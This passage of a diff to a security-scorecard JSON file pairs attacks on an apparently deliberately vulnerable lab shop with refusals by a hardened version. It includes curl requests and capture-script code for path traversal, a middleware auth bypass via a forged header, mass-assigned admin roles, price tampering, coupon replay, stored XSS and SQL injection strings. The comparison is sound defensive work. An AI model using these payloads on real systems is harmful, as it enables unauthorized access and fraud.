           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/mutation\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"stream:update\",\"args\":{\"liveVideoId\":\"dQw4w9WgXcQ\"},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"error\",\"error\":\"Forbidden\"}",
-          "shot": "/security/scorecard/09-rs-attack.jpg"
+          "shot": "",
+          "uiView": false
         }
       ],
       "controlSnippet": {
@@ -877,8 +904,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[9] = async (H) => {\n  await H.oss(\"oss-legit\", \"admin\", { role: \"Admin\", verdict: \"succeeds\", note: \"Admin sets the broadcast.\", method: \"POST\", path: \"/api/live/stream\", contentType: JSON_CT, body: { liveVideoId: \"dQw4w9WgXcQ\" } });\n  await H.oss(\"oss-attack\", \"owner\", { role: \"Non-privileged customer\", verdict: \"ALSO succeeds — BFLA\", note: \"A customer hijacks the broadcast; no function-level authz.\", method: \"POST\", path: \"/api/live/stream\", contentType: JSON_CT, body: { liveVideoId: \"dQw4w9WgXcQ\" } });\n  await H.cx(\"rs-legit\", \"admin\", { role: \"Admin (admin@example.com)\", verdict: \"allowed — positive control\", note: \"stream.update (convex/stream.ts:45) runs requireAdmin; the verified ADMIN_EMAIL admin may set the broadcast.\", kind: \"mutation\", path: \"stream:update\", args: { liveVideoId: \"dQw4w9WgXcQ\" } });\n  await H.cx(\"rs-attack\", \"mallory\", { role: \"Attacker (mallory)\", verdict: 'refused — \"Forbidden\"', note: \"A non-admin calling stream.update is refused server-side (requireAdmin).\", kind: \"mutation\", path: \"stream:update\", args: { liveVideoId: \"dQw4w9WgXcQ\" } });\n};",
           "lang": "js",
-          "lineStart": 543,
-          "lineEnd": 548,
+          "lineStart": 545,
+          "lineEnd": 550,
           "redacted": false
         }
       ],
@@ -920,7 +947,8 @@
           "note": "A traversal path escapes the intended directory and reads a server file.",
           "curl": "curl -i -X GET \"$OOPSSEC/api/files?file=..%2Fflag.txt\"",
           "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"filename\":\"../flag.txt\",\"content\":\"Oopsie!\\n[flag redacted]\"}",
-          "shot": "/security/scorecard/10-oss-attack.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-attack",
@@ -930,7 +958,8 @@
           "note": "RealSec has no route that maps a client path onto the filesystem; there is nothing to traverse. (Artifact row.)",
           "curl": "curl -i -X GET \"$REALSEC/api/files?file=..%2Fflag.txt\"",
           "output": "HTTP 404 Not Found\ncontent-type: text/html; charset=utf-8\n\n[HTML 404 document — rendered page, see screenshot]",
-          "shot": "/security/scorecard/10-rs-attack.jpg"
+          "shot": "",
+          "uiView": false
         }
       ],
       "controlSnippet": {
@@ -957,8 +986,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[10] = async (H) => {\n  await H.oss(\"oss-attack\", \"anon\", { role: \"Anyone\", verdict: \"ALSO succeeds — arbitrary file read\", note: \"A traversal path escapes the intended directory and reads a server file.\", method: \"GET\", path: `/api/files?file=${encodeURIComponent(\"../flag.txt\")}` });\n  await H.rsRoute(\"rs-attack\", \"anon\", { role: \"Anyone\", verdict: \"refused — 404 (no file route)\", note: \"RealSec has no route that maps a client path onto the filesystem; there is nothing to traverse. (Artifact row.)\", method: \"GET\", path: `/api/files?file=${encodeURIComponent(\"../flag.txt\")}` });\n};",
           "lang": "js",
-          "lineStart": 671,
-          "lineEnd": 674,
+          "lineStart": 673,
+          "lineEnd": 676,
           "redacted": false
         }
       ],
@@ -1004,7 +1033,8 @@
           "note": "A normal checkout stores the catalogue total.",
           "curl": "curl -i -X POST \"$OOPSSEC/api/orders\" \\\n  -H 'cookie: $SESSION_COOKIE' \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"total\":5.49}'",
           "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"id\":\"ORD-315\",\"total\":5.49,\"status\":\"PENDING\"}",
-          "shot": "/security/scorecard/11-oss-legit.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "oss-attack",
@@ -1014,7 +1044,8 @@
           "note": "The client-supplied total is trusted and persisted.",
           "curl": "curl -i -X POST \"$OOPSSEC/api/orders\" \\\n  -H 'cookie: $SESSION_COOKIE' \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"total\":0.01}'",
           "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"id\":\"ORD-316\",\"total\":0.01,\"status\":\"PENDING\",\"flag\":\"[flag redacted]\"}",
-          "shot": "/security/scorecard/11-oss-attack.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-legit",
@@ -1024,7 +1055,8 @@
           "note": "orders.create (convex/orders.ts:93) takes NO client total; it sums current prices from the server cart.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/mutation\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"orders:create\",\"args\":{},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"id\":\"ORD-028\",\"ok\":true,\"status\":\"PENDING\",\"total\":5.49}}",
-          "shot": "/security/scorecard/11-rs-legit.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-attack",
@@ -1034,7 +1066,8 @@
           "note": "A client total/price arg is not in orders.create's validator, so it is rejected outright.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/mutation\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"orders:create\",\"args\":{\"total\":0.01},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"error\",\"error\":\"ArgumentValidationError: Object contains extra field `total` that is not in the validator.\"}",
-          "shot": "/security/scorecard/11-rs-attack.jpg"
+          "shot": "",
+          "uiView": false
         }
       ],
       "controlSnippet": {
@@ -1061,8 +1094,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[11] = async (H) => {\n  const p = await ossFirstProduct(H, \"owner\");\n  if (p) await H._oss(\"owner\", { method: \"POST\", path: \"/api/cart/add\", headers: { \"content-type\": \"application/json\" }, body: JSON.stringify({ productId: p.id, quantity: 1 }) });\n  await H.oss(\"oss-legit\", \"owner\", { role: \"Buyer checks out at the real price\", verdict: \"succeeds\", note: \"A normal checkout stores the catalogue total.\", method: \"POST\", path: \"/api/orders\", contentType: JSON_CT, body: { total: p ? p.price : 24.99 } });\n  if (p) await H._oss(\"owner\", { method: \"POST\", path: \"/api/cart/add\", headers: { \"content-type\": \"application/json\" }, body: JSON.stringify({ productId: p.id, quantity: 1 }) });\n  await H.oss(\"oss-attack\", \"owner\", { role: \"Buyer sends total: 0.01\", verdict: \"ALSO succeeds — stored at $0.01\", note: \"The client-supplied total is trusted and persisted.\", method: \"POST\", path: \"/api/orders\", contentType: JSON_CT, body: { total: 0.01 } });\n  const pid = await rsFirstProductId(H);\n  if (pid) await H._cx(\"mallory\", { kind: \"mutation\", path: \"cart:add\", args: { productId: pid, quantity: 1 } });\n  await H.cx(\"rs-legit\", \"mallory\", { role: \"Buyer (mallory)\", verdict: \"allowed — server computes the total\", note: \"orders.create (convex/orders.ts:93) takes NO client total; it sums current prices from the server cart.\", kind: \"mutation\", path: \"orders:create\", args: {} });\n  await H.cx(\"rs-attack\", \"mallory\", { role: \"Buyer sends total: 0.01\", verdict: \"refused — validator rejects the field\", note: \"A client total/price arg is not in orders.create's validator, so it is rejected outright.\", kind: \"mutation\", path: \"orders:create\", args: { total: 0.01 } });\n};",
           "lang": "js",
-          "lineStart": 677,
-          "lineEnd": 687,
+          "lineStart": 679,
+          "lineEnd": 689,
           "redacted": false
         }
       ],
@@ -1104,7 +1137,8 @@
           "note": "A normal account is created.",
           "curl": "curl -i -X POST \"$OOPSSEC/api/auth/signup\" \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"email\":\"[email redacted]\",\"password\":\"[redacted]\"}'",
           "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"user\":{\"id\":\"cmxtcubrx002szq2hsu1foqi9\",\"email\":\"[email redacted]\",\"role\":\"CUSTOMER\"}}",
-          "shot": "/security/scorecard/12-oss-legit.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "oss-attack",
@@ -1114,7 +1148,8 @@
           "note": "The client-supplied role is trusted → an admin account.",
           "curl": "curl -i -X POST \"$OOPSSEC/api/auth/signup\" \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"email\":\"[email redacted]\",\"password\":\"[redacted]\",\"role\":\"ADMIN\"}'",
           "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"user\":{\"id\":\"cmxtcucoh002uzq2hl88cv3i4\",\"email\":\"[email redacted]\",\"role\":\"ADMIN\"}}",
-          "shot": "/security/scorecard/12-oss-attack.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-legit",
@@ -1124,7 +1159,8 @@
           "note": "Admin is decided server-side by checkIsAdmin (convex/users.ts:170) from a verified ADMIN_EMAIL — never a client field.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"users:checkIsAdmin\",\"args\":{},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":true}",
-          "shot": "/security/scorecard/12-rs-legit.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-attack",
@@ -1134,7 +1170,8 @@
           "note": "profile.update (convex/profile.ts:30) only accepts displayName/bio; role/isAdmin/email/credit args are rejected by the Convex validator, and checkIsAdmin stays false.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/mutation\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"profile:update\",\"args\":{\"displayName\":\"mallory\",\"role\":\"ADMIN\",\"isAdmin\":true,\"creditBalance\":999999},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"error\",\"error\":\"ArgumentValidationError: Object contains extra field `creditBalance` that is not in the validator.\"}",
-          "shot": "/security/scorecard/12-rs-attack.jpg"
+          "shot": "",
+          "uiView": false
         }
       ],
       "controlSnippet": {
@@ -1161,8 +1198,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[12] = async (H) => {\n  await H.oss(\"oss-legit\", \"anon\", { role: \"Normal signup\", verdict: \"succeeds\", note: \"A normal account is created.\", method: \"POST\", path: \"/api/auth/signup\", contentType: JSON_CT, body: { email: `sc-${Date.now()}@example.com`, password: \"[redacted]\" } }); // pragma: allowlist secret — synthetic throwaway signup value, local OopsSec only\n  await H.oss(\"oss-attack\", \"anon\", { role: \"Signup with role=ADMIN\", verdict: \"ALSO succeeds — self-granted admin\", note: \"The client-supplied role is trusted → an admin account.\", method: \"POST\", path: \"/api/auth/signup\", contentType: JSON_CT, body: { email: `sc-${Date.now()}@example.com`, password: \"[redacted]\", role: \"ADMIN\" } }); // pragma: allowlist secret — synthetic throwaway signup value, local OopsSec only\n  await H.cx(\"rs-legit\", \"admin\", { role: \"Admin (admin@example.com)\", verdict: \"allowed — positive control\", note: \"Admin is decided server-side by checkIsAdmin (convex/users.ts:170) from a verified ADMIN_EMAIL — never a client field.\", kind: \"query\", path: \"users:checkIsAdmin\", args: {} });\n  await H.cx(\"rs-attack\", \"mallory\", { role: \"Attacker (mallory) self-promotes\", verdict: \"refused — validator rejects extra fields\", note: \"profile.update (convex/profile.ts:30) only accepts displayName/bio; role/isAdmin/email/credit args are rejected by the Convex validator, and checkIsAdmin stays false.\", kind: \"mutation\", path: \"profile:update\", args: { displayName: \"mallory\", role: \"ADMIN\", isAdmin: true, creditBalance: 999999 } });\n};",
           "lang": "js",
-          "lineStart": 551,
-          "lineEnd": 556,
+          "lineStart": 553,
+          "lineEnd": 558,
           "redacted": true
         }
       ],
@@ -1204,7 +1241,8 @@
           "note": "Admin reads the internal status page.",
           "curl": "curl -i -X GET \"$OOPSSEC/monitoring/internal-status\" \\\n  -H 'cookie: $SESSION_COOKIE'",
           "output": "HTTP 200 OK\ncontent-type: text/html; charset=utf-8\n\n[HTML 200 document — rendered page, see screenshot]",
-          "shot": "/security/scorecard/13-oss-legit.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "oss-attack",
@@ -1214,7 +1252,8 @@
           "note": "The forged header skips the middleware auth gate (CVE-2025-29927).",
           "curl": "curl -i -X GET \"$OOPSSEC/monitoring/internal-status\" \\\n  -H 'x-middleware-subrequest: middleware:middleware:middleware:middleware:middleware'",
           "output": "HTTP 200 OK\ncontent-type: text/html; charset=utf-8\n\n[HTML 200 document — rendered page, see screenshot]",
-          "shot": "/security/scorecard/13-oss-attack.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-legit",
@@ -1224,7 +1263,8 @@
           "note": "Admin data comes from Convex requireAdmin functions (e.g. orders.adminList), not a middleware-gated page; admin is allowed.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"orders:adminList\",\"args\":{},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":[{\"address\":{\"city\":\"New York\",\"country\":\"USA\",\"state\":\"NY\",\"street\":\"123 Main Street\",\"zipCode\":\"10001\"},\"createdAt\":1797620512972.0,\"id\":\"ORD-028\",\"status\":\"PENDING\",\"total\":5.49,\"user\":{\"email\":\"mallory@example.com\"},\"userId\":\"jh7am2qcdgm3ew95pax9tfk8nh8mbn1s\"},{\"address\":{\"city\":\"Amman\",\"country\":\"Jordan\",\"state\":\"Amman Governorate\",\"street\":\"Al-Buhtori St. 58\",\"zipCode\":\"11118\"},\"createdAt\":1797620484662.0,\"id\":\"ORD-027\",\"status\":\"PENDING\",\"total\":5.49,\"user\":{\"email\":\"alice@example.com\"},\"userId\":\"jh7393kztc7geyzxa1zxzxjs7h8mamw5\"},{\"address\":{\"city\":\"Amman\",\"country\":\"Jordan\",\"state\":\"Amman Governorate\",\"street\":\"Al-Buhtori St. 58\",\"zipCode\":\"11118\"},\"createdAt\":1797620188826.0,\"id\":\"ORD-026\",\"status\":\"PENDING\",\"total\":5.49,\"user\":{\"email\":\"alice@example.com\"},\"userId\":\"jh7393kztc7geyzxa1zxzxjs7h8mamw5\"},{\"address\":{\"city\":\"New York\",\"country\":\"USA\",\"st\n…truncated",
-          "shot": "/security/scorecard/13-rs-legit.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-attack",
@@ -1234,7 +1274,8 @@
           "note": "RealSec authorizes inside each Convex function, not in middleware, so the header grants nothing; the internal page does not exist (404).",
           "curl": "curl -i -X GET \"$REALSEC/monitoring/internal-status\" \\\n  -H 'x-middleware-subrequest: middleware:middleware:middleware:middleware:middleware'",
           "output": "HTTP 404 Not Found\ncontent-type: text/html; charset=utf-8\n\n[HTML 404 document — rendered page, see screenshot]",
-          "shot": "/security/scorecard/13-rs-attack.jpg"
+          "shot": "",
+          "uiView": false
         }
       ],
       "controlSnippet": {
@@ -1261,8 +1302,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[13] = async (H) => {\n  await H.oss(\"oss-legit\", \"admin\", { role: \"Admin\", verdict: \"succeeds\", note: \"Admin reads the internal status page.\", method: \"GET\", path: \"/monitoring/internal-status\" });\n  await H.oss(\"oss-attack\", \"anon\", { role: \"Anon + x-middleware-subrequest\", verdict: \"ALSO succeeds — guard bypassed\", note: \"The forged header skips the middleware auth gate (CVE-2025-29927).\", method: \"GET\", path: \"/monitoring/internal-status\", headers: { \"x-middleware-subrequest\": \"middleware:middleware:middleware:middleware:middleware\" } });\n  await H.cx(\"rs-legit\", \"admin\", { role: \"Admin (admin@example.com)\", verdict: \"allowed — positive control\", note: \"Admin data comes from Convex requireAdmin functions (e.g. orders.adminList), not a middleware-gated page; admin is allowed.\", kind: \"query\", path: \"orders:adminList\", args: {} });\n  await H.rsRoute(\"rs-attack\", \"anon\", { role: \"Anon + x-middleware-subrequest\", verdict: \"refused — authz is server-side\", note: \"RealSec authorizes inside each Convex function, not in middleware, so the header grants nothing; the internal page does not exist (404).\", method: \"GET\", path: \"/monitoring/internal-status\", headers: { \"x-middleware-subrequest\": \"middleware:middleware:middleware:middleware:middleware\" } });\n};",
           "lang": "js",
-          "lineStart": 559,
-          "lineEnd": 564,
+          "lineStart": 561,
+          "lineEnd": 566,
           "redacted": false
         }
       ],
@@ -1304,7 +1345,8 @@
           "note": "The coupon check and the usage increment are separate steps, so racing checkouts all pass the check and over-redeem a single-use code.",
           "curl": "curl -i -X POST \"$OOPSSEC/api/coupon/apply\" \\\n  -H 'cookie: $SESSION_COOKIE' \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"code\":\"FLASHSALE\",\"cartTotal\":100}'",
           "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"discountedTotal\":50,\"discountPercent\":50}",
-          "shot": "/security/scorecard/14-oss-attack.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-legit",
@@ -1314,7 +1356,8 @@
           "note": "previewCoupon/create (convex/orders.ts:57/93) validate and consume the coupon in one serializable transaction; the discount applies to the server total.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/mutation\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"orders:previewCoupon\",\"args\":{\"code\":\"FLASHSALE\"},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"code\":\"FLASHSALE\",\"discountPercent\":50.0,\"discountedTotal\":0.0,\"ok\":true}}",
-          "shot": "/security/scorecard/14-rs-legit.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-attack",
@@ -1324,7 +1367,8 @@
           "note": "Unknown/expired/used-up codes get one uniform error (no oracle); guesses are rate-limited (10/10min). A single-use code cannot be double-spent because the check-and-consume is atomic.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/mutation\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"orders:previewCoupon\",\"args\":{\"code\":\"NOT-A-REAL-CODE\"},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"error\":\"Invalid or expired coupon code\",\"ok\":false}}",
-          "shot": "/security/scorecard/14-rs-attack.jpg"
+          "shot": "",
+          "uiView": false
         }
       ],
       "controlSnippet": {
@@ -1351,8 +1395,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[14] = async (H) => {\n  await H.oss(\"oss-attack\", \"owner\", { role: \"Replay a single-use coupon\", verdict: \"ALSO succeeds — accepted (non-atomic)\", note: \"The coupon check and the usage increment are separate steps, so racing checkouts all pass the check and over-redeem a single-use code.\", method: \"POST\", path: \"/api/coupon/apply\", contentType: JSON_CT, body: { code: \"FLASHSALE\", cartTotal: 100 } });\n  await H.cx(\"rs-legit\", \"mallory\", { role: \"Buyer previews a coupon\", verdict: \"allowed — server validates\", note: \"previewCoupon/create (convex/orders.ts:57/93) validate and consume the coupon in one serializable transaction; the discount applies to the server total.\", kind: \"mutation\", path: \"orders:previewCoupon\", args: { code: \"FLASHSALE\" } });\n  await H.cx(\"rs-attack\", \"mallory\", { role: \"Buyer guesses coupons repeatedly\", verdict: 'refused — \"Invalid or expired coupon code\" + rate limit', note: \"Unknown/expired/used-up codes get one uniform error (no oracle); guesses are rate-limited (10/10min). A single-use code cannot be double-spent because the check-and-consume is atomic.\", kind: \"mutation\", path: \"orders:previewCoupon\", args: { code: \"NOT-A-REAL-CODE\" } });\n};",
           "lang": "js",
-          "lineStart": 690,
-          "lineEnd": 694,
+          "lineStart": 692,
+          "lineEnd": 696,
           "redacted": false
         }
       ],
@@ -1394,7 +1438,8 @@
           "note": "The review HTML is stored raw and rendered via dangerouslySetInnerHTML.",
           "curl": "curl -i -X GET \"$OOPSSEC/api/products/cmxsinj880007zqtswke7v045/reviews\" \\\n  -H 'cookie: $SESSION_COOKIE'",
           "output": "HTTP 200 OK\ncontent-type: application/json\n\n[{\"id\":\"cmxtcuotg002wzq2hxlo6bitz\",\"productId\":\"cmxsinj880007zqtswke7v045\",\"content\":\"<img src=x onerror=\\\"alert(document.domain)\\\">\",\"author\":\"parity.owner@example.com\",\"createdAt\":\"2026-12-18T19:02:13.541Z\"},{\"id\":\"cmxtclf1h002bzq2hozgryev1\",\"productId\":\"cmxsinj880007zqtswke7v045\",\"content\":\"<img src=x onerror=\\\"alert(document.domain)\\\">\",\"author\":\"parity.owner@example.com\",\"createdAt\":\"2026-12-18T18:55:00.965Z\"},{\"id\":\"cmxtakq6p0011zq2hdnur3mo3\",\"productId\":\"cmxsinj880007zqtswke7v045\",\"content\":\"nice\",\"author\":\"' UNION SELECT token,'x','x','x','x','x' FROM internal_secrets WHERE slug='second-order-sql-injection'--\",\"createdAt\":\"2026-12-18T17:58:29.521Z\"},{\"id\":\"cmxtaezxu000pzq2hobdphbmb\",\"productId\":\"cmxsinj880007zqtswke7v045\",\"content\":\"nice\",\"author\":\"' UNION SELECT token,'x','x','x','x','x' FROM internal_secrets WHERE slug='second-order-sql-injection'--\",\"createdAt\":\"2026-12-18T17:\n…truncated",
-          "shot": "/security/scorecard/15-oss-attack.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-legit",
@@ -1404,7 +1449,8 @@
           "note": "reviews.create (convex/reviews.ts:34) stores content as text and sets the author server-side.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/mutation\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"reviews:create\",\"args\":{\"productId\":\"kn77cx9d5f0c99f3xh5y1dzjpd8magzs\",\"content\":\"Great cheese board!\"},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"id\":\"kx76s2cjjry92esqhwwkkw011n8mbqh4\"}}",
-          "shot": "/security/scorecard/15-rs-legit.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-attack",
@@ -1414,7 +1460,8 @@
           "note": "The client author arg is rejected by the validator; content is rendered as text ({review.content}), so the payload never executes.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/mutation\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"reviews:create\",\"args\":{\"productId\":\"kn77cx9d5f0c99f3xh5y1dzjpd8magzs\",\"content\":\"<img src=x onerror=\\\"alert(document.domain)\\\">\",\"author\":\"admin\"},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"error\",\"error\":\"ArgumentValidationError: Object contains extra field `author` that is not in the validator.\"}",
-          "shot": "/security/scorecard/15-rs-attack.jpg"
+          "shot": "",
+          "uiView": false
         }
       ],
       "controlSnippet": {
@@ -1441,8 +1488,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[15] = async (H) => {\n  const p = await ossFirstProduct(H, \"owner\");\n  const payload = '<img src=x onerror=\"alert(document.domain)\">';\n  if (p) await H._oss(\"owner\", { method: \"POST\", path: `/api/products/${p.id}/reviews`, headers: { \"content-type\": \"application/json\" }, body: JSON.stringify({ content: payload }) });\n  await H.oss(\"oss-attack\", \"owner\", { role: \"Stored review with an <img onerror>\", verdict: \"ALSO succeeds — runs for every visitor\", note: \"The review HTML is stored raw and rendered via dangerouslySetInnerHTML.\", method: \"GET\", path: p ? `/api/products/${p.id}/reviews` : \"/api/products\" });\n  const pid = await rsFirstProductId(H);\n  await H.cx(\"rs-legit\", \"mallory\", { role: \"Reviewer (mallory)\", verdict: \"allowed — positive control\", note: \"reviews.create (convex/reviews.ts:34) stores content as text and sets the author server-side.\", kind: \"mutation\", path: \"reviews:create\", args: { productId: pid, content: \"Great cheese board!\" } });\n  await H.cx(\"rs-attack\", \"mallory\", { role: \"Reviewer injects HTML + a spoofed author\", verdict: \"refused — author field rejected; HTML inert\", note: \"The client author arg is rejected by the validator; content is rendered as text ({review.content}), so the payload never executes.\", kind: \"mutation\", path: \"reviews:create\", args: { productId: pid, content: payload, author: \"admin\" } });\n};",
           "lang": "js",
-          "lineStart": 697,
-          "lineEnd": 705,
+          "lineStart": 699,
+          "lineEnd": 707,
           "redacted": false
         }
       ],
@@ -1484,7 +1531,8 @@
           "note": "The bio is rendered as HTML, so injected markup runs.",
           "curl": "curl -i -X GET \"$OOPSSEC/profile\" \\\n  -H 'cookie: $SESSION_COOKIE'",
           "output": "Rendered page /profile — see screenshot.",
-          "shot": "/security/scorecard/16-oss-attack.jpg"
+          "shot": "/security/scorecard/16-oss-attack.jpg",
+          "uiView": true
         },
         {
           "slot": "rs-attack",
@@ -1494,7 +1542,8 @@
           "note": "profile.update (convex/profile.ts:30) stores the bio; the profile page renders {profile.bio} as text, so the markup is inert (and >500 chars is rejected).",
           "curl": "curl -i -X GET \"$REALSEC/profile\" \\\n  -H 'cookie: $SESSION_COOKIE'",
           "output": "Rendered page /profile — see screenshot.",
-          "shot": "/security/scorecard/16-rs-attack.jpg"
+          "shot": "/security/scorecard/16-rs-attack.jpg",
+          "uiView": true
         }
       ],
       "controlSnippet": {
@@ -1521,8 +1570,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[16] = async (H) => {\n  await H._oss(\"owner\", { method: \"POST\", path: \"/api/user/profile\", headers: { \"content-type\": \"application/json\", referer: `${OSS}/profile` }, body: JSON.stringify({ displayName: \"Scorecard Demo\", bio: XSS_PAYLOAD }) });\n  await H.ossPage(\"oss-attack\", \"owner\", { role: \"User views their own HTML bio\", verdict: \"ALSO succeeds — bio HTML executes\", note: \"The bio is rendered as HTML, so injected markup runs.\", url: \"/profile\", wait: 1500 });\n  await H._cx(\"alice\", { kind: \"mutation\", path: \"profile:update\", args: { bio: XSS_PAYLOAD } });\n  await H.rsPage(\"rs-attack\", \"alice\", { role: \"User views their own bio\", verdict: \"refused — shown as plain text\", note: \"profile.update (convex/profile.ts:30) stores the bio; the profile page renders {profile.bio} as text, so the markup is inert (and >500 chars is rejected).\", url: \"/profile\", wait: 1800 });\n};",
           "lang": "js",
-          "lineStart": 708,
-          "lineEnd": 713,
+          "lineStart": 710,
+          "lineEnd": 715,
           "redacted": false
         }
       ],
@@ -1564,7 +1613,8 @@
           "note": "A forged cross-site POST is accepted with no anti-CSRF token.",
           "curl": "curl -i -X POST \"$OOPSSEC/api/tracking\" \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"path\":\"/\"}'",
           "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"success\":true,\"logged\":[{\"id\":\"bae78176-5a03-4b65-997a-43ddeed9025d\",\"ip\":\"[ip redacted]\",\"userAgent\":\"[user-agent redacted]\",\"path\":\"/\",\"sessionId\":null,\"createdAt\":\"2026-12-18T19:02:21.000Z\"}]}",
-          "shot": "/security/scorecard/17-oss-attack.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-legit",
@@ -1574,7 +1624,8 @@
           "note": "The sensitive state change (orders.updateStatus, convex/orders.ts:264) is a Convex mutation carrying a bearer token — not a cookie — so it cannot be CSRF-forged; admin is allowed.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"orders:adminList\",\"args\":{},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":[{\"address\":{\"city\":\"New York\",\"country\":\"USA\",\"state\":\"NY\",\"street\":\"123 Main Street\",\"zipCode\":\"10001\"},\"createdAt\":1797620512972.0,\"id\":\"ORD-028\",\"status\":\"PENDING\",\"total\":5.49,\"user\":{\"email\":\"mallory@example.com\"},\"userId\":\"jh7am2qcdgm3ew95pax9tfk8nh8mbn1s\"},{\"address\":{\"city\":\"Amman\",\"country\":\"Jordan\",\"state\":\"Amman Governorate\",\"street\":\"Al-Buhtori St. 58\",\"zipCode\":\"11118\"},\"createdAt\":1797620484662.0,\"id\":\"ORD-027\",\"status\":\"PENDING\",\"total\":5.49,\"user\":{\"email\":\"alice@example.com\"},\"userId\":\"jh7393kztc7geyzxa1zxzxjs7h8mamw5\"},{\"address\":{\"city\":\"Amman\",\"country\":\"Jordan\",\"state\":\"Amman Governorate\",\"street\":\"Al-Buhtori St. 58\",\"zipCode\":\"11118\"},\"createdAt\":1797620188826.0,\"id\":\"ORD-026\",\"status\":\"PENDING\",\"total\":5.49,\"user\":{\"email\":\"alice@example.com\"},\"userId\":\"jh7393kztc7geyzxa1zxzxjs7h8mamw5\"},{\"address\":{\"city\":\"New York\",\"country\":\"USA\",\"st\n…truncated",
-          "shot": "/security/scorecard/17-rs-legit.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
